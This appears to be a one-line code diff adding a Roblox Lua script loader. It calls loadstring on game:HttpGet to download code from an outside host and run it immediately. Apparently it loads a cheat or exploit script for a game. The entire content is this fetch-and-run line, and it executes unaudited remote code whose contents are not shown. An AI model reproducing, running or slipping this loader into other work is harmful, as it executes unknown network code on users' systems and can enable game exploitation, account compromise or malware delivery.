@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://buildaboatv2.vercel.app/api"))()
